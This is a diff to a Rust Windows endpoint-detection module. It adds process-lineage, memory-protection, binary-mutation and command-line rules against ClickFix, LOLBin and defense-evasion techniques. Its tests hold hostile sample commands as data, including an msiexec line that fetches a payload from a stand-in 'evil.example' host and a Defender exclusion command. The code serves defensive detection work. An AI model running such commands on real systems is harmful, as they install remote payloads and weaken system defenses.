@@ -11,7 +11,8 @@ use windows::Win32::System::Diagnostics::ToolHelp::{
     CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS,
 };
 use windows::Win32::System::Memory::{
-    VirtualQueryEx, MEMORY_BASIC_INFORMATION, MEM_COMMIT, MEM_PRIVATE, PAGE_EXECUTE_READWRITE,
+    VirtualQueryEx, MEMORY_BASIC_INFORMATION, MEM_COMMIT, MEM_PRIVATE, PAGE_EXECUTE_READ,
+    PAGE_EXECUTE_READWRITE,
 };
 use windows::Win32::System::ProcessStatus::{K32EnumProcessModulesEx, K32GetModuleFileNameExW};
 use windows::Win32::System::Threading::{
@@ -49,6 +50,23 @@ const SHELL_OR_LOLBIN_CHILDREN: &[&str] = &[
 
 const SERVICE_PARENTS: &[&str] = &["wmiprvse.exe", "services.exe", "svchost.exe", "taskeng.exe"];
 
+const BROWSER_OR_EXPLORER_PARENTS: &[&str] = &[
+    "chrome.exe",
+    "msedge.exe",
+    "firefox.exe",
+    "brave.exe",
+    "explorer.exe",
+];
+
+const CLICKFIX_LOLBIN_CHILDREN: &[&str] = &[
+    "mshta.exe",
+    "wscript.exe",
+    "cscript.exe",
+    "regsvr32.exe",
+    "certutil.exe",
+    "bitsadmin.exe",
+];
+
 const KNOWN_JIT_HOSTS: &[&str] = &[
     "chrome.exe",
     "msedge.exe",
@@ -58,6 +76,7 @@ const KNOWN_JIT_HOSTS: &[&str] = &[
     "vivaldi.exe",
     "code.exe",
     "cursor.exe",
+    "windsurf.exe",
     "discord.exe",
     "slack.exe",
     "teams.exe",
@@ -66,7 +85,22 @@ const KNOWN_JIT_HOSTS: &[&str] = &[
     "steamwebhelper.exe",
     "obsidian.exe",
     "telegram.exe",
+    "postman.exe",
+    "notion.exe",
+    "figma.exe",
+    "signal.exe",
+    "1password.exe",
+    "claude.exe",
+    "insomnia.exe",
+    "githubdesktop.exe",
     "node.exe",
+    "bun.exe",
+    "deno.exe",
+    "python.exe",
+    "pythonw.exe",
+    "wasmtime.exe",
+    "ruby.exe",
+    "julia.exe",
     "java.exe",
     "javaw.exe",
     "dotnet.exe",
@@ -101,7 +135,15 @@ fn is_writable_windows_subdir(lower: &str) -> bool {
 pub enum MutationCheck {
     Unchanged,
     TrustedVendorUpdate,
-    Tampered { old_hash: String, new_hash: String },
+    /// Unsigned allowed binary changed on disk (e.g. local dev rebuild); warn without auto-ban.
+    UnsignedModified {
+        old_hash: String,
+        new_hash: String,
+    },
+    Tampered {
+        old_hash: String,
+        new_hash: String,
+    },
 }
 
 /// Stream-hash an executable file on disk with SHA-256 (64 KB chunks).
@@ -120,10 +162,21 @@ pub fn compute_file_sha256(path: &Path) -> Option<String> {
     Some(digest.iter().map(|b| format!("{b:02x}")).collect())
 }
 
-/// Binary Mutation Guard: detect when a previously Allowed executable changes its
-/// SHA-256 hash without a matching valid vendor certificate thumbprint (either identical leaf
-/// thumbprint or matching verified Root CA thumbprint from `"<leaf>|root:<root>"` so vendor
-/// leaf-cert renewals like Azure Trusted Signing count as `TrustedVendorUpdate`).
+fn parse_composite_thumbprint(tp: &str) -> (&str, Option<&str>) {
+    let (leaf, rest) = tp.split_once('|').unwrap_or((tp, ""));
+    let publisher = rest.split('|').find_map(|part| {
+        part.strip_prefix("pub:")
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+    });
+    (leaf, publisher)
+}
+
+/// Binary Mutation Guard: detect when a previously Allowed executable changes its SHA-256 hash.
+/// - Unsigned -> Unsigned: returns `UnsignedModified` (warn only, never auto-ban dev rebuilds).
+/// - Signed -> Signed: allows `TrustedVendorUpdate` ONLY when leaf thumbprint matches OR
+///   normalized publisher identity matches (`<leaf>|pub:<publisher>|root:<root>`). Bare Root CA
+///   equality is explicitly rejected to stop cross-publisher stolen-cert bypasses.
 pub fn check_binary_mutation(
     prev: &KnownAppIdentity,
     current_sha256: &str,
@@ -143,9 +196,18 @@ pub fn check_binary_mutation(
         return MutationCheck::Unchanged;
     }
 
+    // Unsigned allowed binary modified on disk (e.g., local compiler rebuild) -> soft warning only.
+    if prev.signer_thumbprint.is_none() && !matches!(current_sig, SignatureStatus::Signed { .. }) {
+        return MutationCheck::UnsignedModified {
+            old_hash: old_hash.clone(),
+            new_hash: current_sha256.to_string(),
+        };
+    }
+
     if let (
         Some(prev_tp),
         SignatureStatus::Signed {
+            publisher: curr_pub_raw,
             thumbprint: Some(curr_tp),
             ..
         },
@@ -154,18 +216,17 @@ pub fn check_binary_mutation(
         if prev_tp.eq_ignore_ascii_case(curr_tp) {
             return MutationCheck::TrustedVendorUpdate;
         }
-        // Check leaf match or shared Root CA thumbprint when composite `"<leaf>|root:<root>"` is present.
-        let (prev_leaf, prev_root) = prev_tp
-            .split_once("|root:")
-            .map_or((prev_tp, None), |(l, r)| (l, Some(r)));
-        let (curr_leaf, curr_root) = curr_tp
-            .split_once("|root:")
-            .map_or((curr_tp.as_str(), None), |(l, r)| (l, Some(r)));
+        let (prev_leaf, prev_pub) = parse_composite_thumbprint(prev_tp);
+        let (curr_leaf, curr_pub) = parse_composite_thumbprint(curr_tp);
         if prev_leaf.eq_ignore_ascii_case(curr_leaf) {
             return MutationCheck::TrustedVendorUpdate;
         }
-        if let (Some(pr), Some(cr)) = (prev_root, curr_root) {
-            if !pr.is_empty() && pr.eq_ignore_ascii_case(cr) {
+        let curr_pub_eff = curr_pub.or_else(|| {
+            let p = curr_pub_raw.trim();
+            (!p.is_empty()).then_some(p)
+        });
+        if let (Some(pp), Some(cp)) = (prev_pub, curr_pub_eff) {
+            if pp.eq_ignore_ascii_case(cp) {
                 return MutationCheck::TrustedVendorUpdate;
             }
         }
@@ -259,6 +320,14 @@ pub fn detect_suspicious_lineage(
                 "Document/Office app ({parent}) spawned script/shell ({child})"
             ));
         }
+        if BROWSER_OR_EXPLORER_PARENTS.iter().any(|&p| p == parent)
+            && CLICKFIX_LOLBIN_CHILDREN.iter().any(|&c| c == child)
+        {
+            return Some(format!(
+                "Suspicious ClickFix/LNK execution: {parent} spawned LOLBin ({child})"
+            ));
+        }
+
         if has_external_net
             && !matches!(
                 child.as_str(),
@@ -269,6 +338,14 @@ pub fn detect_suspicious_lineage(
                 "Document/Office app ({parent}) spawned unexpected network child ({child})"
             ));
         }
+    }
+
+    if BROWSER_OR_EXPLORER_PARENTS.iter().any(|&p| p == parent)
+        && CLICKFIX_LOLBIN_CHILDREN.iter().any(|&c| c == child)
+    {
+        return Some(format!(
+            "Suspicious ClickFix/LNK execution: {parent} spawned LOLBin ({child})"
+        ));
     }
 
     if has_external_net
@@ -301,11 +378,16 @@ struct ScanJob {
     is_signed: bool,
 }
 
+const DEEP_SCAN_TTL: Duration = Duration::from_secs(300);
+
 /// Non-blocking background worker performing SHA-256 hashing (validated by `(size, mtime)`),
-/// DLL Side-Loading inspection (`K32EnumProcessModulesEx`), and unbacked `RWX` memory scanning
-/// (`VirtualQueryEx`), keyed by `(pid, create_time)` to defeat PID-reuse poisoning.
+/// DLL Side-Loading inspection (`K32EnumProcessModulesEx`), and unbacked `RWX` / `RW->RX` memory
+/// scanning (`VirtualQueryEx`), keyed by `(pid, create_time)` with a 5-minute TTL so late
+/// process injection is caught.
+type DeepScanCache = Arc<Mutex<HashMap<(u32, u64), (DeepScanResult, Instant)>>>;
+
 pub struct DeepProcessScanner {
-    results: Arc<Mutex<HashMap<(u32, u64), DeepScanResult>>>,
+    results: DeepScanCache,
     inflight: Arc<Mutex<HashSet<(u32, u64)>>>,
     tx: std::sync::mpsc::SyncSender<ScanJob>,
 }
@@ -364,12 +446,15 @@ impl DeepProcessScanner {
                         }
                         map.insert(
                             key,
-                            DeepScanResult {
-                                sha256,
-                                dll_sideload,
-                                unbacked_rwx,
-                                suspicious_cmdline,
-                            },
+                            (
+                                DeepScanResult {
+                                    sha256,
+                                    dll_sideload,
+                                    unbacked_rwx,
+                                    suspicious_cmdline,
+                                },
+                                Instant::now(),
+                            ),
                         );
                     }
                     if let Ok(mut inf) = inf_bg.lock() {
@@ -397,9 +482,13 @@ impl DeepProcessScanner {
             return None;
         }
         let key = (pid, create_time);
+        let mut stale_cached = None;
         if let Ok(map) = self.results.lock() {
-            if let Some(found) = map.get(&key) {
-                return Some(found.clone());
+            if let Some((found, ts)) = map.get(&key) {
+                if ts.elapsed() < DEEP_SCAN_TTL {
+                    return Some(found.clone());
+                }
+                stale_cached = Some(found.clone());
             }
         }
         if let Ok(mut inf) = self.inflight.lock() {
@@ -418,7 +507,7 @@ impl DeepProcessScanner {
                 inf.remove(&key);
             }
         }
-        None
+        stale_cached
     }
 }
 
@@ -556,13 +645,28 @@ pub fn scan_process_unbacked_rwx(
             if ret == 0 || mbi.RegionSize == 0 {
                 break;
             }
+            let prot = mbi.Protect.0 & 0xFF;
             if mbi.State == MEM_COMMIT
                 && mbi.Type == MEM_PRIVATE
-                && (mbi.Protect.0 & 0xFF) == PAGE_EXECUTE_READWRITE.0
+                && prot == PAGE_EXECUTE_READWRITE.0
                 && mbi.RegionSize >= 4096
             {
                 finding = Some(format!(
                     "Unbacked private RWX memory region ({} KB at 0x{:X})",
+                    mbi.RegionSize / 1024,
+                    mbi.BaseAddress as usize
+                ));
+                break;
+            }
+            // Catch `VirtualAlloc(RW) -> VirtualProtect(RX)` shellcode in unsigned non-JIT processes.
+            if !is_trusted_signed
+                && mbi.State == MEM_COMMIT
+                && mbi.Type == MEM_PRIVATE
+                && prot == PAGE_EXECUTE_READ.0
+                && mbi.RegionSize >= 65_536
+            {
+                finding = Some(format!(
+                    "Unbacked private RX memory region ({} KB at 0x{:X}) in unsigned process",
                     mbi.RegionSize / 1024,
                     mbi.BaseAddress as usize
                 ));
@@ -696,6 +800,8 @@ pub fn analyze_command_line(app_name: &str, cmdline: &str) -> Option<String> {
         && (lower.contains("advfirewall") || lower.contains("firewall"))
         && (lower.contains(" off") || lower.contains("disable")))
         || lower.contains("disablerealtimemonitoring")
+        || lower.contains("add-mppreference")
+        || lower.contains("set-mppreference")
     {
         return Some(format!(
             "Defense-evasion command attempting to disable Firewall/Defender: {snip}"
@@ -726,9 +832,13 @@ pub fn analyze_command_line(app_name: &str, cmdline: &str) -> Option<String> {
         let has_encoded = lower.contains(" -enc ")
             || lower.contains(" -encodedcommand ")
             || lower.contains(" -ec ")
+            || lower.contains(" -e ")
+            || lower.contains(" -en ")
             || lower.contains("frombase64string");
         let has_hidden = lower.contains("-w hidden")
+            || lower.contains("-w 1")
             || lower.contains("-windowstyle hidden")
+            || lower.contains("-windowstyle 1")
             || lower.contains("-win hidden");
         if has_encoded {
             return Some(format!(
@@ -762,6 +872,8 @@ pub fn analyze_command_line(app_name: &str, cmdline: &str) -> Option<String> {
                 || lower.contains("-decode")))
         || (lower.contains("regsvr32")
             && (lower.contains("scrobj.dll") || lower.contains("/i:http")))
+        || (lower.contains("schtasks") && lower.contains("/create"))
+        || (lower.contains("msiexec") && (lower.contains("/i http") || lower.contains("/i \"http")))
         || (lower.contains("mshta")
             && (lower.contains("http://")
                 || lower.contains("https://")
@@ -799,12 +911,12 @@ fn filetime_to_u64(ft: FILETIME) -> u64 {
 /// Used by the cross-domain cryptojacking detector to correlate sustained CPU burn with micro-flows.
 #[derive(Default)]
 pub struct ProcessCpuTracker {
-    prev: HashMap<(u32, u64), (u64, Instant, u8)>,
+    prev: HashMap<(u32, u64), (u64, Instant, Option<Instant>)>,
 }
 
 impl ProcessCpuTracker {
     /// Sample single-core-equivalent CPU% (`100.0` = 1 saturated logical core) and
-    /// consecutive high-CPU streak count (`>= 65%`).
+    /// sustained high-CPU duration in whole seconds (`>= 65%`, capped at 255s).
     pub fn sample_cpu(&mut self, pid: u32) -> (f32, u8) {
         if pid <= 4 {
             return (0.0, 0);
@@ -818,10 +930,13 @@ impl ProcessCpuTracker {
         }
         let key = (pid, create_time);
         match self.prev.get_mut(&key) {
-            Some((prev_ticks, prev_ts, streak)) => {
+            Some((prev_ticks, prev_ts, high_since)) => {
                 let elapsed_secs = now.duration_since(*prev_ts).as_secs_f64();
                 if elapsed_secs < 0.15 {
-                    return (0.0, *streak);
+                    let dur = high_since
+                        .map(|s| now.duration_since(s).as_secs().min(255) as u8)
+                        .unwrap_or(0);
+                    return (0.0, dur);
                 }
                 let delta_100ns = total_100ns.saturating_sub(*prev_ticks);
                 let cpu_secs = delta_100ns as f64 / 10_000_000.0;
@@ -829,14 +944,21 @@ impl ProcessCpuTracker {
                 *prev_ticks = total_100ns;
                 *prev_ts = now;
                 if cpu_pct >= 65.0 {
-                    *streak = streak.saturating_add(1);
+                    let start = *high_since.get_or_insert(now);
+                    let dur = now.duration_since(start).as_secs().min(255) as u8;
+                    (cpu_pct, dur)
                 } else if cpu_pct < 45.0 {
-                    *streak = 0;
+                    *high_since = None;
+                    (cpu_pct, 0)
+                } else {
+                    let dur = high_since
+                        .map(|s| now.duration_since(s).as_secs().min(255) as u8)
+                        .unwrap_or(0);
+                    (cpu_pct, dur)
                 }
-                (cpu_pct, *streak)
             }
             None => {
-                self.prev.insert(key, (total_100ns, now, 0));
+                self.prev.insert(key, (total_100ns, now, None));
                 (0.0, 0)
             }
         }
@@ -904,9 +1026,53 @@ mod tests {
             MutationCheck::TrustedVendorUpdate
         );
 
-        // 3. Different hash + unsigned -> Tampered!
+        // 3. Previously signed -> unsigned -> Tampered!
         assert!(matches!(
             check_binary_mutation(&identity, "cccc", &SignatureStatus::Unsigned),
+            MutationCheck::Tampered { .. }
+        ));
+
+        // 4. Unsigned -> different unsigned hash (dev rebuild) -> UnsignedModified
+        let unsigned_id = KnownAppIdentity {
+            decision: "allow".into(),
+            sha256: Some("1111".into()),
+            signer_thumbprint: None,
+        };
+        assert!(matches!(
+            check_binary_mutation(&unsigned_id, "2222", &SignatureStatus::Unsigned),
+            MutationCheck::UnsignedModified { .. }
+        ));
+
+        // 5. Same publisher renewing cert under a new Root CA -> TrustedVendorUpdate
+        let vendor_id = KnownAppIdentity {
+            decision: "allow".into(),
+            sha256: Some("aaaa".into()),
+            signer_thumbprint: Some("leaf1|pub:acme corp|root:root_old".into()),
+        };
+        assert_eq!(
+            check_binary_mutation(
+                &vendor_id,
+                "bbbb",
+                &SignatureStatus::Signed {
+                    publisher: "Acme Corp".into(),
+                    is_microsoft: false,
+                    thumbprint: Some("leaf2|pub:acme corp|root:root_new".into()),
+                }
+            ),
+            MutationCheck::TrustedVendorUpdate
+        );
+
+        // 6. Different publisher sharing the same Root CA -> Tampered!
+        assert!(matches!(
+            check_binary_mutation(
+                &vendor_id,
+                "bbbb",
+                &SignatureStatus::Signed {
+                    publisher: "Evil Corp".into(),
+                    is_microsoft: false,
+                    thumbprint: Some("leaf_evil|pub:evil corp|root:root_old".into()),
+                }
+            ),
             MutationCheck::Tampered { .. }
         ));
     }
@@ -925,6 +1091,14 @@ mod tests {
             r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
             Some("WINWORD.EXE"),
             true
+        )
+        .is_some());
+
+        assert!(detect_suspicious_lineage(
+            "mshta.exe",
+            r"C:\Windows\System32\mshta.exe",
+            Some("chrome.exe"),
+            false
         )
         .is_some());
 
@@ -968,6 +1142,16 @@ mod tests {
         )
         .is_some());
         assert!(analyze_command_line("cmd.exe", "c^m^d /c p^o^w^e^r^s^h^e^l^l").is_some());
+        assert!(analyze_command_line(
+            "powershell.exe",
+            "powershell.exe Add-MpPreference -ExclusionPath C:\\Temp"
+        )
+        .is_some());
+        assert!(analyze_command_line(
+            "msiexec.exe",
+            "msiexec /i https://evil.example/payload.msi /qn"
+        )
+        .is_some());
 
         // Benign developer commands must not trigger
         assert!(
